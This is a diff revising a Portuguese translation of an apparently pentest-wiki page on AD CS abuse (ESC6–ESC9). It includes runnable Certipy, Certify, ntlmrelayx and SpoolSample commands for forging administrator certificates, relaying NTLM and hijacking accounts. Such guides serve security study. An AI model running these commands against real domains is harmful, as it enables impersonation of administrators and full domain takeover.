-O assunto discutido na [**publicação da CQure Academy**](https://cqureacademy.com/blog/enhanced-key-usage) também aborda as implicações do sinalizador **`EDITF_ATTRIBUTESUBJECTALTNAME2`**, conforme descritas pela Microsoft. Quando ativada em uma Autoridade de Certificação (CA), essa configuração permite incluir **valores definidos pelo usuário** no **nome alternativo do assunto** em **qualquer solicitação**, inclusive nas criadas a partir do Active Directory®. Consequentemente, isso permite que um **invasor** se inscreva usando **qualquer template** configurado para **autenticação** de domínio — especificamente, os disponíveis para inscrição de usuários **sem privilégios**, como o template User padrão. Assim, é possível obter um certificado que permita ao invasor se autenticar como administrador de domínio ou como **qualquer outra entidade ativa** no domínio.<sup>[[9]](#references)</sup>
+O tema abordado na [**publicação da CQure Academy**](https://cqureacademy.com/blog/enhanced-key-usage) também trata das implicações do sinalizador **`EDITF_ATTRIBUTESUBJECTALTNAME2`** , conforme descrito pela Microsoft. Essa configuração, quando ativada em uma Autoridade de Certificação (CA), permite a inclusão de **valores definidos pelo usuário** no **nome alternativo do sujeito** em **qualquer solicitação**, inclusive nas criadas a partir do Active Directory®. Consequentemente, essa configuração permite que um **invasor** se inscreva por meio de **qualquer modelo** configurado para **autenticação** de domínio — especificamente, aqueles disponíveis para inscrição de usuários **sem privilégios** , como o modelo padrão de Usuário. Assim, é possível obter um certificado que permita ao invasor se autenticar como administrador de domínio ou como **qualquer outra entidade ativa** no domínio.<sup>[[9]](#references)</sup>
 
-**Nota**: A abordagem para adicionar **nomes alternativos** a uma Solicitação de Assinatura de Certificado (CSR), por meio do argumento `-attrib "SAN:"` em `certreq.exe` (chamado de “Name Value Pairs”), **difere** da estratégia de exploração de SANs no ESC1. A distinção está em **como as informações da conta são encapsuladas**: em um atributo do certificado, em vez de uma extensão.
+**Observação**: a abordagem para acrescentar **nomes alternativos** a uma Solicitação de Assinatura de Certificado (CSR), por meio do argumento `-attrib "SAN:"` no `certreq.exe` (referido como “Pares nome-valor”), **difere** da estratégia de exploração de SANs no ESC1. Aqui, a diferença está em **como as informações da conta são encapsuladas** — em um atributo do certificado, e não em uma extensão.
 
-### Abuso
+### <span class="translation-source-anchor" id="abuse-3"></span>Abuso
 
 Para verificar se a configuração está ativada, as organizações podem usar o seguinte comando com `certutil.exe`:
 
@@ -251,7 +251,7 @@ Para verificar se a configuração está ativada, as organizações podem usar o
 certutil -config "CA_HOST\CA_NAME" -getreg "policy\EditFlags"
 ```
 
-Esta operação emprega essencialmente **acesso remoto ao registro**; portanto, uma abordagem alternativa poderia ser:
+Essa operação usa essencialmente o **acesso remoto ao registro**; portanto, uma abordagem alternativa seria:
 
 ```bash
 reg.exe query \\<CA_SERVER>\HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\CertSvc\Configuration\<CA_NAME>\PolicyModules\CertificateAuthority_MicrosoftDefault.Policy\ /v EditFlags
@@ -268,45 +268,45 @@ Certify.exe request /ca:dc.domain.local\theshire-DC-CA /template:User /altname:l
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -template User -upn administrator@corp.local
 ```
 
-Para alterar essas configurações, supondo que se possuam direitos de **administrador do domínio** ou equivalentes, o seguinte comando pode ser executado em qualquer estação de trabalho:
+Para alterar essas configurações, supondo que se tenham privilégios de **administrador de domínio** ou equivalentes, é possível executar o seguinte comando em qualquer estação de trabalho:
 
 ```bash
 certutil -config "CA_HOST\CA_NAME" -setreg policy\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2
 ```
 
-Para desabilitar esta configuração no seu ambiente, a flag pode ser removida com:
+Para desativar essa configuração no seu ambiente, o sinalizador pode ser removido com:
 
 ```bash
 certutil -config "CA_HOST\CA_NAME" -setreg policy\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2
 ```
 
 > [!WARNING]
-> Após as atualizações de segurança de maio de 2022, os **certificados** recém-emitidos conterão uma **extensão de segurança** que incorpora a propriedade `objectSid` do **solicitante**. Para ESC1, esse SID é derivado do SAN especificado. No entanto, para **ESC6**, o SID corresponde ao `objectSid` do **solicitante**, não ao SAN.\
-> Para explorar ESC6, é essencial que o sistema seja suscetível a ESC10 (Weak Certificate Mappings), que prioriza o **SAN em vez da nova extensão de segurança**.
+> Após as atualizações de segurança de maio de 2022, os novos **certificados** emitidos conterão uma **extensão de segurança** que incorpora a propriedade **`objectSid` do solicitante**. No ESC1, esse SID é derivado do SAN especificado. No entanto, no **ESC6**, o SID corresponde ao **`objectSid` do solicitante**, não ao SAN.\
+> Para explorar o ESC6, é essencial que o sistema seja vulnerável ao ESC10 (mapeamentos de certificados fracos), que prioriza o **SAN em vez da nova extensão de segurança**.
 
-## Controle de Acesso Vulnerável da Autoridade de Certificação - ESC7
+## <span class="translation-source-anchor" id="vulnerable-certificate-authority-access-control---esc7"></span>Controle de acesso vulnerável da Autoridade de Certificação - ESC7
 
-### Ataque 1
+### <span class="translation-source-anchor" id="attack-1"></span>Ataque 1
 
-#### Explicação
+#### <span class="translation-source-anchor" id="explanation-6"></span>Explicação
 
-O controle de acesso de uma autoridade de certificação é mantido por meio de um conjunto de permissões que regem as ações da CA. Essas permissões podem ser visualizadas acessando `certsrv.msc`, clicando com o botão direito em uma CA, selecionando as propriedades e navegando até a guia Segurança. Além disso, as permissões podem ser enumeradas usando o módulo PSPKI com comandos como:
+O controle de acesso de uma autoridade de certificação é mantido por meio de um conjunto de permissões que regem as ações da CA. Essas permissões podem ser consultadas acessando `certsrv.msc`, clicando com o botão direito do mouse em uma CA, selecionando Propriedades e, em seguida, acessando a guia Segurança. Além disso, é possível enumerar as permissões usando o módulo PSPKI com comandos como:
 
 ```bash
 Get-CertificationAuthority -ComputerName dc.domain.local | Get-CertificationAuthorityAcl | select -expand Access
 ```
 
-Isso fornece informações sobre os direitos principais, a saber, **`ManageCA`** e **`ManageCertificates`**, que correspondem às funções de “administrador da CA” e “Gerenciador de Certificados”, respectivamente.<sup>[[6]](#references)</sup>
+Isso fornece informações sobre os principais direitos, a saber, **`ManageCA`** e **`ManageCertificates`**, correspondentes, respectivamente, às funções de “administrador da CA” e “gerente de certificados”.<sup>[[6]](#references)</sup>
 
-#### Abuso
+#### <span class="translation-source-anchor" id="abuse-4"></span>Abuso
 
-Ter direitos **`ManageCA`** em uma autoridade certificadora permite que o principal manipule configurações remotamente usando o PSPKI. Isso inclui ativar a flag **`EDITF_ATTRIBUTESUBJECTALTNAME2`** para permitir a especificação de SAN em qualquer template, um aspecto crítico da escalada de domínio.
+Ter direitos **`ManageCA`** em uma autoridade de certificação permite que o principal manipule as configurações remotamente usando o PSPKI. Isso inclui alternar o sinalizador **`EDITF_ATTRIBUTESUBJECTALTNAME2`** para permitir a especificação de SAN em qualquer modelo, um aspecto crucial da escalada de domínio.
 
-É possível simplificar esse processo usando o cmdlet **Enable-PolicyModuleFlag** do PSPKI, que permite fazer modificações sem interação direta com a GUI.
+A simplificação desse processo é possível com o uso do cmdlet **Enable-PolicyModuleFlag** do PSPKI, permitindo modificações sem interação direta com a interface gráfica.
 
-Ter direitos **`ManageCertificates`** facilita a aprovação de solicitações pendentes, contornando efetivamente a proteção “aprovação pelo gerenciador de certificados da CA”.
+Ter direitos **`ManageCertificates`** facilita a aprovação de solicitações pendentes, contornando efetivamente a proteção de "aprovação do gerente de certificados da CA".
 
-É possível usar uma combinação dos módulos **Certify** e **PSPKI** para solicitar, aprovar e baixar um certificado:
+Uma combinação dos módulos **Certify** e **PSPKI** pode ser usada para solicitar, aprovar e baixar um certificado:
 
 ```bash
 # Request a certificate that will require an approval
@@ -324,26 +324,26 @@ Get-CertificationAuthority -ComputerName dc.domain.local | Get-PendingRequest -R
 Certify.exe download /ca:dc.domain.local\theshire-DC-CA /id:336
 ```
 
-### Ataque 2
+### <span class="translation-source-anchor" id="attack-2"></span>Ataque 2
 
-#### Explicação
+#### <span class="translation-source-anchor" id="explanation-7"></span>Explicação
 
 > [!WARNING]
-> No **ataque anterior**, as permissões **`Manage CA`** foram usadas para **habilitar** a flag **EDITF_ATTRIBUTESUBJECTALTNAME2** e realizar o **ataque ESC6**, mas isso não terá efeito até que o serviço da CA (`CertSvc`) seja reiniciado. Quando um usuário tem o direito de acesso `Manage CA`, ele também pode **reiniciar o serviço**. No entanto, isso **não significa que o usuário possa reiniciar o serviço remotamente**. Além disso, o E**SC6 pode não funcionar pronto para uso** na maioria dos ambientes com patches aplicados, devido às atualizações de segurança de maio de 2022.
+> No **ataque anterior** , as permissões **`Manage CA`** foram usadas para **habilitar** o sinalizador **EDITF_ATTRIBUTESUBJECTALTNAME2** para realizar o **ataque ESC6**, mas isso não terá efeito até que o serviço da CA (`CertSvc`) seja reiniciado. Quando um usuário tem o direito de acesso `Manage CA`, também tem permissão para **reiniciar o serviço**. No entanto, isso **não significa que o usuário possa reiniciar o serviço remotamente**. Além disso, o **ESC6 pode não funcionar imediatamente** na maioria dos ambientes com patches instalados, devido às atualizações de segurança de maio de 2022.
 
-Portanto, outro ataque é apresentado aqui.
+Por isso, outro ataque é apresentado aqui.
 
-Pré-requisitos:
+Perquisites:
 
 - Apenas a permissão **`ManageCA`**
-- Permissão **`Manage Certificates`** (pode ser concedida por meio de **`ManageCA`**)
-- O template de certificado **`SubCA`** deve estar **habilitado** (pode ser habilitado por meio de **`ManageCA`**)
+- Permissão **`Manage Certificates`** (pode ser concedida a partir de **`ManageCA`**)
+- O modelo de certificado **`SubCA`** precisa estar **habilitado** (pode ser habilitado a partir de **`ManageCA`**)
 
-A técnica se baseia no fato de que usuários com os direitos de acesso `Manage CA` _e_ `Manage Certificates` podem **emitir solicitações de certificado que falharam**. O template de certificado **`SubCA`** é **vulnerável a ESC1**, mas **somente administradores** podem se inscrever no template. Assim, um **usuário** pode **solicitar** a inscrição no **`SubCA`** — o que será **negado** —, mas **depois o gerente emitirá o certificado**.<sup>[[6]](#references)</sup>
+A técnica se baseia no fato de que usuários com os direitos de acesso `Manage CA` _e_ `Manage Certificates` podem **emitir solicitações de certificado reprovadas**. O modelo de certificado **`SubCA`** é **vulnerável ao ESC1**, mas **somente administradores** podem se inscrever no modelo. Assim, um **usuário** pode **solicitar** inscrição no **`SubCA`** — o que será **negado** —, mas **depois o gerente poderá emitir o certificado**.<sup>[[6]](#references)</sup>
 
-#### Abuso
+#### <span class="translation-source-anchor" id="abuse-5"></span>Abuso
 
-Você pode **conceder a si mesmo o direito de acesso `Manage Certificates`** adicionando seu usuário como um novo oficial.
+Você pode **conceder a si mesmo o direito de acesso `Manage Certificates`** , adicionando seu usuário como um novo agente.
 
 ```bash
 certipy ca -ca 'corp-DC-CA' -add-officer john -username john@corp.local -password Passw0rd
@@ -352,7 +352,7 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully added officer 'John' on 'corp-DC-CA'
 ```
 
-O template **`SubCA`** pode ser **habilitado na CA** com o parâmetro `-enable-template`. Por padrão, o template `SubCA` está habilitado.
+O modelo **`SubCA`** pode ser **habilitado na CA** com o parâmetro `-enable-template`. Por padrão, o modelo `SubCA` está habilitado.
 
 ```bash
 # List templates
@@ -366,9 +366,9 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully enabled 'SubCA' on 'corp-DC-CA'
 ```
 
-Se tivermos cumprido os pré-requisitos para este ataque, podemos começar **solicitando um certificado baseado no template `SubCA`**.
+Se cumprimos os pré-requisitos para este ataque, podemos começar por **solicitar um certificado com base no modelo `SubCA`**.
 
-**Essa solicitação será negad**a**, mas salvaremos a chave privada e anotaremos o ID da solicitação.
+**Esta solicitação será negada**, mas guardaremos a chave privada e anotaremos o ID da solicitação.
 
 ```bash
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -template SubCA -upn administrator@corp.local
@@ -382,7 +382,7 @@ Would you like to save the private key? (y/N) y
 [-] Failed to request certificate
 ```
 
-Com nossas permissões **`Manage CA` e `Manage Certificates`**, podemos então emitir a solicitação de certificado que falhou usando o comando `ca` e o parâmetro `-issue-request <request ID>`.
+Com as nossas permissões **`Manage CA` e `Manage Certificates`**, podemos então **emitir a solicitação de certificado recusada** com o comando `ca` e o parâmetro `-issue-request <request ID>`.
 
 ```bash
 certipy ca -ca 'corp-DC-CA' -issue-request 785 -username john@corp.local -password Passw0rd
@@ -391,7 +391,7 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully issued certificate
 ```
 
-E, por fim, podemos **recuperar o certificado emitido** com o comando `req` e o parâmetro `-retrieve <request ID>`.
+E, por fim, podemos **obter o certificado emitido** com o comando `req` e o parâmetro `-retrieve <request ID>`.
 
 ```bash
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -retrieve 785
@@ -405,77 +405,77 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Saved certificate and private key to 'administrator.pfx'
 ```
 
-### Ataque 3 – Abuso da extensão Manage Certificates (SetExtension)
+### <span class="translation-source-anchor" id="attack-3--manage-certificates-extension-abuse-setextension"></span>Ataque 3 – Abuso da extensão Manage Certificates (SetExtension)
 
-#### Explicação
+#### <span class="translation-source-anchor" id="explanation-8"></span>Explicação
 
-Além dos abusos clássicos de ESC7 (habilitar atributos EDITF ou aprovar solicitações pendentes), o **Certify 2.0** revelou uma nova primitiva que requer apenas a função *Manage Certificates* (também chamada de **Certificate Manager / Officer**) na Enterprise CA.<sup>[[3]](#references)</sup>
+Além dos abusos clássicos de ESC7 (habilitar atributos EDITF ou aprovar solicitações pendentes), o **Certify 2.0** revelou uma nova primitiva que requer apenas a função *Manage Certificates* (também conhecida como **Certificate Manager / Officer**) na CA empresarial.<sup>[[3]](#references)</sup>
 
-O método RPC `ICertAdmin::SetExtension` pode ser executado por qualquer principal com a função *Manage Certificates*. Embora esse método fosse tradicionalmente usado por CAs legítimas para atualizar extensões em solicitações **pendentes**, um atacante pode abusar dele para **adicionar uma extensão de certificado *não padrão*** (por exemplo, um OID personalizado de *Certificate Issuance Policy*, como `1.1.1.1`) a uma solicitação aguardando aprovação.
+O método RPC `ICertAdmin::SetExtension` pode ser executado por qualquer principal que tenha a permissão *Manage Certificates*.  Embora o método fosse tradicionalmente usado por CAs legítimas para atualizar extensões em solicitações **pendentes** , um atacante pode abusar dele para **acrescentar uma extensão de certificado não padrão** (por exemplo, um OID personalizado de política de emissão de certificado, como `1.1.1.1`) a uma solicitação que aguarda aprovação.
 
-Como o template visado **não define um valor padrão para essa extensão**, a CA NÃO substituirá o valor controlado pelo atacante quando a solicitação for emitida. Portanto, o certificado resultante conterá uma extensão escolhida pelo atacante, que pode:
+Como o modelo visado **não define um valor padrão para essa extensão**, a CA NÃO substituirá o valor controlado pelo atacante quando a solicitação for finalmente emitida. Portanto, o certificado resultante contém uma extensão escolhida pelo atacante, que pode:
 
-* Atender aos requisitos de Application / Issuance Policy de outros templates vulneráveis (levando à escalação de privilégios).
+* Atender aos requisitos de política de aplicativo/emissão de outros modelos vulneráveis (levando à escalada de privilégios).
 * Injetar EKUs ou políticas adicionais que concedam ao certificado uma confiança inesperada em sistemas de terceiros.
 
-Em resumo, *Manage Certificates* — antes considerada a parte “menos poderosa” de ESC7 — agora pode ser usada para obter escalação completa de privilégios ou persistência de longo prazo, sem alterar a configuração da CA nem exigir o direito mais restritivo *Manage CA*.
+Em resumo, *Manage Certificates* — anteriormente considerada a metade “menos poderosa” de ESC7 — agora pode ser usada para uma escalada completa de privilégios ou persistência de longo prazo, sem alterar a configuração da CA nem exigir o direito mais restritivo *Manage CA* .
 
-#### Abusando da primitiva com Certify 2.0
+#### <span class="translation-source-anchor" id="abusing-the-primitive-with-certify-20"></span>Abusando da primitiva com Certify 2.0
 
-1. **Envie uma solicitação de certificado que permaneça *pendente*.** Isso pode ser forçado usando um template que exija aprovação do gerente:
+1. **Envie uma solicitação de certificado que permaneça *pendente*.** Isso pode ser garantido usando um modelo que exige aprovação do gerente:
    ```powershell
    Certify.exe request --ca SERVER\\CA-NAME --template SecureUser --subject "CN=User" --manager-approval
    # Take note of the returned Request ID
    ```
 
-2. **Anexe uma extensão personalizada à solicitação pendente** usando o novo comando `manage-ca`:
+2. **Acrescente uma extensão personalizada à solicitação pendente** usando o novo comando `manage-ca`:
    ```powershell
    Certify.exe manage-ca --ca SERVER\\CA-NAME \
                      --request-id 1337 \
                      --set-extension "1.1.1.1=DER,10,01 01 00 00"  # fake issuance-policy OID
    ```
-   *Se o modelo ainda não definir a extensão *Políticas de Emissão de Certificados*, o valor acima será preservado após a emissão.*
+   Se o modelo ainda não definir a extensão Certificate Issuance Policies, o valor acima será mantido após a emissão.
 
-3. **Emita a solicitação** (se sua função também tiver direitos de aprovação de *Gerenciar Certificados*) ou aguarde a aprovação de um operador. Após a emissão, baixe o certificado:
+3. **Emita a solicitação** (se a sua função também tiver direitos de aprovação *Manage Certificates* ) ou aguarde a aprovação de um operador. Depois de emitido, baixe o certificado:
    ```powershell
    Certify.exe request-download --ca SERVER\\CA-NAME --id 1337
    ```
 
-4. O certificado resultante agora contém o OID de política de emissão malicioso e pode ser usado em ataques subsequentes (por exemplo, ESC13, escalonamento de domínio etc.).
+4. O certificado resultante agora contém o OID malicioso de política de emissão e pode ser usado em ataques subsequentes (por exemplo, ESC13, escalada de domínio etc.).
 
-> NOTA: O mesmo ataque pode ser executado com Certipy ≥ 4.7 por meio do comando `ca` e do parâmetro `-set-extension`.
+> NOTA: O mesmo ataque pode ser executado com o Certipy ≥ 4.7 usando o comando `ca` e o parâmetro `-set-extension`.
 
-## NTLM Relay para endpoints HTTP do AD CS – ESC8
+## <span class="translation-source-anchor" id="ntlm-relay-to-ad-cs-http-endpoints--esc8"></span>Relay de NTLM para endpoints HTTP do AD CS – ESC8
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-9"></span>Explicação
 
 > [!TIP]
-> Em ambientes onde o **AD CS está instalado**, se houver um **endpoint de web enrollment vulnerável** e pelo menos um **certificate template publicado** que permita **inscrição de computadores do domínio e autenticação de cliente** (como o template padrão **`Machine`**), um atacante poderá comprometer **qualquer computador com o serviço spooler ativo**!
+> Em ambientes onde o **AD CS está instalado**, se existir um **endpoint de inscrição Web vulnerável** e pelo menos um **modelo de certificado estiver publicado** que permita **a inscrição de computadores do domínio e a autenticação de cliente** (como o modelo padrão **`Machine`** ), torna-se possível que **qualquer computador com o serviço de spooler ativo seja comprometido por um atacante**!
 
-O AD CS oferece suporte a vários **métodos de inscrição baseados em HTTP**, disponibilizados por meio de funções adicionais de servidor que os administradores podem instalar. Essas interfaces de inscrição de certificados baseadas em HTTP são suscetíveis a **ataques NTLM relay**. A partir de uma **máquina comprometida, um atacante pode se passar por qualquer conta do AD que autentique por NTLM de entrada**. Enquanto se passa pela conta da vítima, o atacante pode acessar essas interfaces web para **solicitar um certificado de autenticação de cliente usando os certificate templates `User` ou `Machine`**.
+O AD CS é compatível com vários **métodos de inscrição baseados em HTTP** , disponibilizados por meio de funções adicionais de servidor que os administradores podem instalar. Essas interfaces de inscrição de certificados baseada em HTTP são suscetíveis a **ataques de retransmissão NTLM**. Um invasor, a partir de uma **máquina comprometida, pode se passar por qualquer conta do AD que se autentique por NTLM de entrada**. Ao se passar pela conta da vítima, um invasor pode acessar essas interfaces Web para **solicitar um certificado de autenticação de cliente usando os modelos de certificado `User` ou `Machine`**.
 
-- A **interface de web enrollment** (um aplicativo ASP antigo disponível em `http://<caserver>/certsrv/`) usa somente HTTP por padrão, o que não oferece proteção contra ataques NTLM relay. Além disso, ela permite explicitamente apenas autenticação NTLM por meio do cabeçalho HTTP Authorization, tornando inaplicáveis métodos de autenticação mais seguros, como Kerberos.
-- O **Certificate Enrollment Service** (CES), o **Certificate Enrollment Policy** (CEP) Web Service e o **Network Device Enrollment Service** (NDES) oferecem suporte à autenticação negotiate por meio do cabeçalho HTTP Authorization por padrão. A autenticação negotiate **oferece suporte tanto a** Kerberos quanto a **NTLM**, permitindo que um atacante **rebaixe a autenticação para NTLM** durante ataques relay. Embora esses serviços web habilitem HTTPS por padrão, o HTTPS, por si só, **não protege contra ataques NTLM relay**. A proteção contra ataques NTLM relay em serviços HTTPS só é possível quando o HTTPS é combinado com channel binding. Infelizmente, o AD CS não ativa o Extended Protection for Authentication no IIS, necessário para o channel binding.<sup>[[6]](#references)</sup>
+- A **interface de inscrição na Web** (um aplicativo ASP antigo disponível em `http://<caserver>/certsrv/`), usa HTTP por padrão, o que não oferece proteção contra ataques de retransmissão NTLM. Além disso, ela permite explicitamente apenas a autenticação NTLM por meio do cabeçalho HTTP Authorization, tornando inaplicáveis métodos de autenticação mais seguros, como o Kerberos.
+- O **Serviço de Inscrição de Certificados** (CES), o **Serviço Web de Política de Inscrição de Certificados** (CEP) e o **Serviço de Inscrição de Dispositivos de Rede** (NDES) são compatíveis, por padrão, com a autenticação Negotiate por meio do cabeçalho HTTP Authorization. A autenticação Negotiate **é compatível com** Kerberos e **NTLM**, permitindo que um invasor **rebaixe para** a autenticação NTLM durante ataques de retransmissão. Embora esses serviços Web habilitem HTTPS por padrão, o HTTPS, por si só, **não protege contra ataques de retransmissão NTLM**. A proteção contra ataques de retransmissão NTLM em serviços HTTPS só é possível quando o HTTPS é combinado com a vinculação de canal. Infelizmente, o AD CS não ativa a Proteção Estendida para Autenticação no IIS, necessária para a vinculação de canal.<sup>[[6]](#references)</sup>
 
-Um **problema** comum em ataques NTLM relay é a **curta duração das sessões NTLM** e a incapacidade do atacante de interagir com serviços que **exigem assinatura NTLM**.
+Um **problema** comum dos ataques de retransmissão NTLM é a **curta duração das sessões NTLM** e a incapacidade do invasor de interagir com serviços que **exigem assinatura NTLM**.
 
-Ainda assim, essa limitação pode ser superada explorando um ataque NTLM relay para obter um certificado para o usuário, pois o período de validade do certificado determina a duração da sessão, e o certificado pode ser usado com serviços que **exigem assinatura NTLM**. Para obter instruções sobre como usar um certificado roubado, consulte:
+No entanto, essa limitação é superada ao explorar um ataque de retransmissão NTLM para obter um certificado para o usuário, pois o período de validade do certificado determina a duração da sessão, e o certificado pode ser usado com serviços que **exigem assinatura NTLM**. Para obter instruções sobre como usar um certificado roubado, consulte:
 
 
 {{#ref}}
 account-persistence.md
 {{#endref}}
 
-Outra limitação dos ataques NTLM relay é que **uma conta de vítima precisa autenticar-se em uma máquina controlada pelo atacante**. O atacante pode esperar ou tentar **forçar** essa autenticação:
+Outra limitação dos ataques de retransmissão NTLM é que **uma conta de vítima precisa se autenticar em uma máquina controlada pelo invasor**. O invasor pode esperar ou tentar **forçar** essa autenticação:
 
 
 {{#ref}}
 ../printers-spooler-service-abuse.md
 {{#endref}}
 
-### **Abuso**
+### <span class="translation-source-anchor" id="abuse-6"></span>**Exploração**
 
-O `cas` do [**Certify**](https://github.com/GhostPack/Certify) enumera **endpoints HTTP do AD CS habilitados**:<sup>[[4]](#references)</sup>
+[**Certify**](https://github.com/GhostPack/Certify)’s `cas` enumera **pontos de extremidade HTTP do AD CS habilitados**:<sup>[[4]](#references)</sup>
 
 ```
 Certify.exe cas
@@ -483,7 +483,7 @@ Certify.exe cas
 
 <figure><img src="../../../images/image (72).png" alt=""><figcaption></figcaption></figure>
 
-A propriedade `msPKI-Enrollment-Servers` é usada pelas Autoridades de Certificação (CAs) empresariais para armazenar endpoints do Serviço de Inscrição de Certificados (CES). Esses endpoints podem ser analisados e listados usando a ferramenta **Certutil.exe**:
+A propriedade `msPKI-Enrollment-Servers` é usada pelas Autoridades de Certificação (CAs) corporativas para armazenar pontos de extremidade do Serviço de Inscrição de Certificados (CES). É possível analisar e listar esses pontos de extremidade usando a ferramenta **Certutil.exe**:
 
 ```
 certutil.exe -enrollmentServerURL -config DC01.DOMAIN.LOCAL\DOMAIN-CA
@@ -498,7 +498,7 @@ Get-CertificationAuthority | select Name,Enroll* | Format-List *
 
 <figure><img src="../../../images/image (940).png" alt=""><figcaption></figcaption></figure>
 
-#### Abuso com Certify
+#### <span class="translation-source-anchor" id="abuse-with-certify"></span>Exploração com Certify
 
 ```bash
 ## In the victim machine
@@ -515,11 +515,11 @@ proxychains ntlmrelayx.py -t http://<AC Server IP>/certsrv/certfnsh.asp -smb2sup
 execute-assembly C:\SpoolSample\SpoolSample\bin\Debug\SpoolSample.exe <victim> <compromised>
 ```
 
-#### Abuso com [Certipy](https://github.com/ly4k/Certipy)
+#### <span class="translation-source-anchor" id="abuse-with-certipy"></span>Exploração com [Certipy](https://github.com/ly4k/Certipy)
 
-Por padrão, o Certipy faz a solicitação de certificado com base no template `Machine` ou `User`, determinado pelo fato de o nome da conta sendo relayed terminar ou não em `$`. É possível especificar um template alternativo usando o parâmetro `-template`.
+Por padrão, o Certipy faz a solicitação de certificado com base no modelo `Machine` ou `User`, determinado pelo fato de o nome da conta retransmitida terminar ou não em `$`. É possível especificar outro modelo usando o parâmetro `-template`.
 
-Uma técnica como [PetitPotam](https://github.com/ly4k/PetitPotam) pode então ser usada para forçar a autenticação. Ao lidar com controladores de domínio, é necessário especificar `-template DomainController`.
+Uma técnica como [PetitPotam](https://github.com/ly4k/PetitPotam) pode então ser usada para coagir a autenticação. Ao lidar com controladores de domínio, é necessário especificar `-template DomainController`.
 
 ```bash
 certipy relay -ca ca.corp.local
@@ -534,81 +534,81 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Exiting...
 ```
 
-## No Security Extension - ESC9 <a href="#id-5485" id="id-5485"></a>
+## <span class="translation-source-anchor" id="no-security-extension---esc9"></span>Sem extensão de segurança - ESC9 <a href="#id-5485" id="id-5485"></a>
 
-### Explicação
+### <span class="translation-source-anchor" id="explanation-10"></span>Explicação
 
-O valor **`CT_FLAG_NO_SECURITY_EXTENSION`** (`0x80000`) de **`msPKI-Enrollment-Flag`**, chamado ESC9, omite a extensão SID `szOID_NTDS_CA_SECURITY_EXT` de um certificado. Exemplos mais antigos de ESC9 dependem do comportamento de compatibilidade do KDC (`StrongCertificateBindingEnforcement=1`) ou de uma rota separada de mapeamento fraco do Schannel. O valor `1` é uma **configuração histórica de compatibilidade**, não um padrão atual: a Microsoft informa que a substituição do KDC deixou de ser compatível com a atualização de segurança do Windows de 9 de setembro de 2025. Verifique as atualizações aplicadas ao alvo e o endpoint de autenticação antes de aplicar uma receita antiga.<sup>[[7]](#references)</sup> Consulte as [orientações de implantação da Microsoft](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
+O valor **`CT_FLAG_NO_SECURITY_EXTENSION`** (`0x80000`) de **`msPKI-Enrollment-Flag`**, denominado ESC9, omite a extensão SID `szOID_NTDS_CA_SECURITY_EXT` de um certificado. Exemplos mais antigos de ESC9 dependem do comportamento de compatibilidade do KDC (`StrongCertificateBindingEnforcement=1`) ou de uma rota separada de mapeamento fraco do Schannel. O valor `1` é uma **configuração histórica de compatibilidade**, não um padrão atual: a Microsoft afirma que a substituição do KDC deixou de ter suporte com a atualização de segurança do Windows de 9 de setembro de 2025. Verifique as atualizações instaladas no destino e o endpoint de autenticação real antes de aplicar uma receita antiga.<sup>[[7]](#references)</sup> Consulte [orientações de implementação da Microsoft](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers).
 
-As condições em que a configuração dessa flag se torna relevante incluem:
+As condições em que a configuração desse sinalizador se torna relevante incluem:
 
-- Em um KDC antigo e compatível, a política efetiva de vinculação de certificados permite o mapeamento; alternativamente, o endpoint do Schannel habilita separadamente o mapeamento UPN por meio do bit `0x4` de `CertificateMappingMethods`.
-- O certificado está marcado com a flag `CT_FLAG_NO_SECURITY_EXTENSION` na configuração `msPKI-Enrollment-Flag`.
+- Em um KDC antigo e compatível, a política efetiva de vinculação de certificados permite o mapeamento; alternativamente, o endpoint do Schannel habilita separadamente o mapeamento de UPN por meio do bit `0x4` de `CertificateMappingMethods`.
+- O certificado está marcado com o sinalizador `CT_FLAG_NO_SECURITY_EXTENSION` na configuração `msPKI-Enrollment-Flag`.
 - O certificado especifica qualquer EKU de autenticação de cliente.
-- Há permissões `GenericWrite` sobre alguma conta para comprometer outra.
+- Há permissões `GenericWrite` sobre qualquer conta para comprometer outra.
 
-### Cenário de abuso
+### <span class="translation-source-anchor" id="abuse-scenario"></span>Cenário de abuso
 
-Suponha que `John@corp.local` tenha permissões `GenericWrite` sobre `Jane@corp.local` e queira comprometer `Administrator@corp.local`. O modelo de certificado `ESC9`, no qual `Jane@corp.local` tem permissão para se inscrever, está configurado com a flag `CT_FLAG_NO_SECURITY_EXTENSION` na configuração `msPKI-Enrollment-Flag`.
+Suponha que `John@corp.local` tenha permissões `GenericWrite` sobre `Jane@corp.local`, com o objetivo de comprometer `Administrator@corp.local`. O modelo de certificado `ESC9`, no qual `Jane@corp.local` tem permissão para se inscrever, está configurado com o sinalizador `CT_FLAG_NO_SECURITY_EXTENSION` na configuração `msPKI-Enrollment-Flag`.
 
-Inicialmente, o hash de `Jane` é obtido usando Shadow Credentials, graças às permissões `GenericWrite` de `John`:
+Primeiro, obtém-se o hash de `Jane` usando Shadow Credentials, graças à permissão `GenericWrite` de `John`:
 
 ```bash
 certipy shadow auto -username John@corp.local -password Passw0rd! -account Jane
 ```
 
-Posteriormente, o `userPrincipalName` de `Jane` é modificado para `Administrator`, omitindo intencionalmente a parte do domínio `@corp.local`:
+Em seguida, o `userPrincipalName` de `Jane` é alterado para `Administrator`, omitindo intencionalmente a parte do domínio `@corp.local`:
 
 ```bash
 certipy account update -username John@corp.local -password Passw0rd! -user Jane -upn Administrator
 ```
 
-Essa modificação não viola as restrições, visto que `Administrator@corp.local` permanece distinto do `userPrincipalName` de `Administrator`.
+Essa modificação não viola as restrições, visto que `Administrator@corp.local` continua distinto do `userPrincipalName` de `Administrator`.
